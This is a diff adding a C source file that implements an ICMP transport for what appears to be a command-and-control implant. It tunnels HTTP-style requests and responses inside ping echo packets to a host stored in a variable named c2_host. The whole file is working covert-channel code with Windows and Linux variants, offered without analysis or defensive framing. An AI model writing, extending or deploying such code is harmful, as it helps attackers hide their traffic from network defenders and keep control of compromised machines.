@@ -1,0 +1,250 @@
+#include "transport_icmp.h"
+#include "hotpatch.h"
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#define ICMP_MAGIC   0x47525654  /* "GRVT" */
+#define ICMP_MAX_CHUNK 1400
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+
+/* ICMP header for raw socket */
+typedef struct {
+    unsigned char  type;
+    unsigned char  code;
+    unsigned short checksum;
+    unsigned short id;
+    unsigned short seq;
+} icmp_hdr_t;
+
+static unsigned short _icmp_cksum(const void *data, int len) {
+    const unsigned short *p = (const unsigned short *)data;
+    unsigned long sum = 0;
+    while (len > 1) { sum += *p++; len -= 2; }
+    if (len == 1) sum += *(const unsigned char *)p;
+    sum = (sum >> 16) + (sum & 0xffff);
+    sum += (sum >> 16);
+    return (unsigned short)(~sum);
+}
+
+static char *icmp_request(const char *path, const char *hdrs,
+                           const void *body, int body_len, int *resp_len) {
+    WSADATA wsa;
+    WSAStartup(MAKEWORD(2,2), &wsa);
+
+    SOCKET sock = socket(AF_INET, SOCK_RAW, IPPROTO_ICMP);
+    if (sock == INVALID_SOCKET) return NULL;
+
+    DWORD tv = 15000;
+    setsockopt(sock, SOL_SOCKET, SO_RCVTIMEO, (const char *)&tv, sizeof(tv));
+
+    struct sockaddr_in dst;
+    memset(&dst, 0, sizeof(dst));
+    dst.sin_family = AF_INET;
+    dst.sin_addr.s_addr = inet_addr((const char *)g_hp.c2_host);
+
+    /* Build payload: magic(4) + path\nhdrs\nbody */
+    /* Lengths, not separators: HTTP headers contain CRLF. */
+    int path_len = (int)strlen(path);
+    int hdr_len = hdrs ? (int)strlen(hdrs) : 0;
+    int meta_len = 8 + path_len + hdr_len;
+    int total = 8 + meta_len + body_len; /* magic(4) + total(4) + data */
+    unsigned char *payload = (unsigned char *)calloc(1, total);
+    payload[0] = (ICMP_MAGIC >> 24) & 0xff;
+    payload[1] = (ICMP_MAGIC >> 16) & 0xff;
+    payload[2] = (ICMP_MAGIC >> 8) & 0xff;
+    payload[3] = ICMP_MAGIC & 0xff;
+    payload[4] = (total >> 24) & 0xff;
+    payload[5] = (total >> 16) & 0xff;
+    payload[6] = (total >> 8) & 0xff;
+    payload[7] = total & 0xff;
+    payload[8] = (path_len >> 24) & 0xff;
+    payload[9] = (path_len >> 16) & 0xff;
+    payload[10] = (path_len >> 8) & 0xff;
+    payload[11] = path_len & 0xff;
+    payload[12] = (hdr_len >> 24) & 0xff;
+    payload[13] = (hdr_len >> 16) & 0xff;
+    payload[14] = (hdr_len >> 8) & 0xff;
+    payload[15] = hdr_len & 0xff;
+    int pos = 16;
+    memcpy(payload + pos, path, path_len); pos += path_len;
+    if (hdr_len) { memcpy(payload + pos, hdrs, hdr_len); pos += hdr_len; }
+    if (body && body_len > 0) memcpy(payload + pos, body, body_len);
+
+    unsigned short seq_id = (unsigned short)(rand() & 0xffff);
+
+    /* Send in chunks to stay under MTU */
+    for (int off = 0; off < total; off += ICMP_MAX_CHUNK) {
+        int chunk = total - off;
+        if (chunk > ICMP_MAX_CHUNK) chunk = ICMP_MAX_CHUNK;
+
+        int pkt_sz = sizeof(icmp_hdr_t) + chunk;
+        unsigned char *pkt = (unsigned char *)calloc(1, pkt_sz);
+        icmp_hdr_t *hdr = (icmp_hdr_t *)pkt;
+        hdr->type = 8; /* echo request */
+        hdr->code = 0;
+        hdr->id = htons(seq_id);
+        hdr->seq = htons((unsigned short)(off / ICMP_MAX_CHUNK));
+        memcpy(pkt + sizeof(icmp_hdr_t), payload + off, chunk);
+        hdr->checksum = _icmp_cksum(pkt, pkt_sz);
+
+        sendto(sock, (const char *)pkt, pkt_sz, 0,
+               (struct sockaddr *)&dst, sizeof(dst));
+        free(pkt);
+    }
+    free(payload);
+
+    /* Receive echo reply with response data */
+    unsigned char resp_buf[4096];
+    char *result = NULL;
+    int result_len = 0;
+
+    for (int tries = 0; tries < 5; tries++) {
+        int got = (int)recvfrom(sock, (char *)resp_buf, sizeof(resp_buf), 0, NULL, NULL);
+        if (got <= 0) break;
+
+        /* Skip IP header (first 20 bytes typically) */
+        int ip_hdr_len = (resp_buf[0] & 0x0f) * 4;
+        if (got <= ip_hdr_len + (int)sizeof(icmp_hdr_t) + 4) continue;
+
+        icmp_hdr_t *rhdr = (icmp_hdr_t *)(resp_buf + ip_hdr_len);
+        if (rhdr->type != 0) continue; /* not echo reply */
+        if (ntohs(rhdr->id) != seq_id) continue;
+
+        unsigned char *rdata = resp_buf + ip_hdr_len + sizeof(icmp_hdr_t);
+        int rdata_len = got - ip_hdr_len - sizeof(icmp_hdr_t);
+
+        /* Check magic */
+        if (rdata_len < 4) continue;
+        unsigned int magic = (rdata[0] << 24) | (rdata[1] << 16) | (rdata[2] << 8) | rdata[3];
+        if (magic != ICMP_MAGIC) continue;
+
+        result_len = rdata_len - 4;
+        result = (char *)calloc(1, result_len + 1);
+        memcpy(result, rdata + 4, result_len);
+        break;
+    }
+
+    closesocket(sock);
+    if (resp_len) *resp_len = result_len;
+    return result;
+}
+
+#else /* Linux */
+
+#include <unistd.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <netinet/ip_icmp.h>
+#include <arpa/inet.h>
+
+static unsigned short _icmp_cksum(const void *data, int len) {
+    const unsigned short *p = (const unsigned short *)data;
+    unsigned long sum = 0;
+    while (len > 1) { sum += *p++; len -= 2; }
+    if (len == 1) sum += *(const unsigned char *)p;
+    sum = (sum >> 16) + (sum & 0xffff);
+    sum += (sum >> 16);
+    return (unsigned short)(~sum);
+}
+
+static char *icmp_request(const char *path, const char *hdrs,
+                           const void *body, int body_len, int *resp_len) {
+    int sock = socket(AF_INET, SOCK_RAW, IPPROTO_ICMP);
+    if (sock < 0) return NULL;
+
+    struct timeval tv = { 15, 0 };
+    setsockopt(sock, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+
+    struct sockaddr_in dst;
+    memset(&dst, 0, sizeof(dst));
+    dst.sin_family = AF_INET;
+    inet_pton(AF_INET, (const char *)g_hp.c2_host, &dst.sin_addr);
+
+    /* Lengths, not separators: HTTP headers contain CRLF. */
+    int path_len = (int)strlen(path);
+    int hdr_len = hdrs ? (int)strlen(hdrs) : 0;
+    int meta_len = 8 + path_len + hdr_len;
+    int total = 8 + meta_len + body_len; /* magic(4) + total(4) + data */
+    unsigned char *payload = (unsigned char *)calloc(1, total);
+    payload[0] = (ICMP_MAGIC >> 24) & 0xff;
+    payload[1] = (ICMP_MAGIC >> 16) & 0xff;
+    payload[2] = (ICMP_MAGIC >> 8) & 0xff;
+    payload[3] = ICMP_MAGIC & 0xff;
+    payload[4] = (total >> 24) & 0xff;
+    payload[5] = (total >> 16) & 0xff;
+    payload[6] = (total >> 8) & 0xff;
+    payload[7] = total & 0xff;
+    payload[8] = (path_len >> 24) & 0xff;
+    payload[9] = (path_len >> 16) & 0xff;
+    payload[10] = (path_len >> 8) & 0xff;
+    payload[11] = path_len & 0xff;
+    payload[12] = (hdr_len >> 24) & 0xff;
+    payload[13] = (hdr_len >> 16) & 0xff;
+    payload[14] = (hdr_len >> 8) & 0xff;
+    payload[15] = hdr_len & 0xff;
+    int pos = 16;
+    memcpy(payload + pos, path, path_len); pos += path_len;
+    if (hdr_len) { memcpy(payload + pos, hdrs, hdr_len); pos += hdr_len; }
+    if (body && body_len > 0) memcpy(payload + pos, body, body_len);
+
+    unsigned short seq_id = (unsigned short)(rand() & 0xffff);
+
+    for (int off = 0; off < total; off += ICMP_MAX_CHUNK) {
+        int chunk = total - off;
+        if (chunk > ICMP_MAX_CHUNK) chunk = ICMP_MAX_CHUNK;
+
+        int pkt_sz = sizeof(struct icmphdr) + chunk;
+        unsigned char *pkt = (unsigned char *)calloc(1, pkt_sz);
+        struct icmphdr *hdr = (struct icmphdr *)pkt;
+        hdr->type = ICMP_ECHO;
+        hdr->code = 0;
+        hdr->un.echo.id = htons(seq_id);
+        hdr->un.echo.sequence = htons((unsigned short)(off / ICMP_MAX_CHUNK));
+        memcpy(pkt + sizeof(struct icmphdr), payload + off, chunk);
+        hdr->checksum = _icmp_cksum(pkt, pkt_sz);
+
+        sendto(sock, pkt, pkt_sz, 0,
+               (struct sockaddr *)&dst, sizeof(dst));
+        free(pkt);
+    }
+    free(payload);
+
+    unsigned char resp_buf[4096];
+    char *result = NULL;
+    int result_len = 0;
+
+    for (int tries = 0; tries < 5; tries++) {
+        int got = (int)recvfrom(sock, resp_buf, sizeof(resp_buf), 0, NULL, NULL);
+        if (got <= 0) break;
+
+        int ip_hdr_len = (resp_buf[0] & 0x0f) * 4;
+        if (got <= ip_hdr_len + (int)sizeof(struct icmphdr) + 4) continue;
+
+        struct icmphdr *rhdr = (struct icmphdr *)(resp_buf + ip_hdr_len);
+        if (rhdr->type != ICMP_ECHOREPLY) continue;
+        if (ntohs(rhdr->un.echo.id) != seq_id) continue;
+
+        unsigned char *rdata = resp_buf + ip_hdr_len + sizeof(struct icmphdr);
+        int rdata_len = got - ip_hdr_len - (int)sizeof(struct icmphdr);
+
+        if (rdata_len < 4) continue;
+        unsigned int magic = (rdata[0] << 24) | (rdata[1] << 16) | (rdata[2] << 8) | rdata[3];
+        if (magic != ICMP_MAGIC) continue;
+
+        result_len = rdata_len - 4;
+        result = (char *)calloc(1, result_len + 1);
+        memcpy(result, rdata + 4, result_len);
+        break;
+    }
+
+    close(sock);
+    if (resp_len) *resp_len = result_len;
+    return result;
+}
+
+#endif
+
+const transport_t tr_icmp = { "icmp", icmp_request };
